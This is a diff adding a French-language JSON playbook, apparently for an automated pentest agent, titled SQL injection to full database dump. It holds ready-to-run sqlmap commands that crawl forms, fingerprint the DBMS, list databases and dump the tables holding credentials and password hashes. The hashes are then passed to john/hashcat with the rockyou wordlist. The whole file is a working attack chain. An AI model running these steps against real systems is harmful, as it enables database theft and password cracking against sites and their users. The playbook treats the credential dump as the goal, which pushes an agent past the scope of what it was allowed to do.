@@ -1,0 +1,15 @@
+{
+  "id": "sqli-dump-db",
+  "title": "Injection SQL → dump complète des bases",
+  "objective": "détecter une SQLi, identifier le SGBD, lister les bases, extraire les identifiants/hashs, vérifier la criticité",
+  "tools": ["sqlmap", "ghauri", "commix", "curl"],
+  "stages": [
+    { "name": "Détection crawl+forms", "tool": "sqlmap", "cmd": "sqlmap -u URL/ --crawl=2 --forms --batch --level=2 --risk=2 --smart --random-agent --threads=4" },
+    { "name": "Identifier DBMS", "tool": "sqlmap", "cmd": "sqlmap -u URL/ --batch --dbms=* --banner → fingerprint type + version" },
+    { "name": "Lister les bases", "tool": "sqlmap", "cmd": "sqlmap -u URL/ --batch --dbs" },
+    { "name": "Dump ciblé non-système", "tool": "sqlmap", "cmd": "sqlmap -u URL/ --batch -D DB --dump-all --stop=150 → identifiants/hashs" },
+    { "name": "Auto-crack des hashs", "tool": "john/hashcat", "cmd": "Identifier format → cracker-agent (wordlist rockyou)" }
+  ],
+  "outcomes": "bases accessibles + identifiants/hashs récupérés, prêts pour le cracker-agent",
+  "rationale": "D'abord dump des tables contenant users/passwords. --stop=150 limite le volume. Le dump est la première preuve d'impact critique."
+}
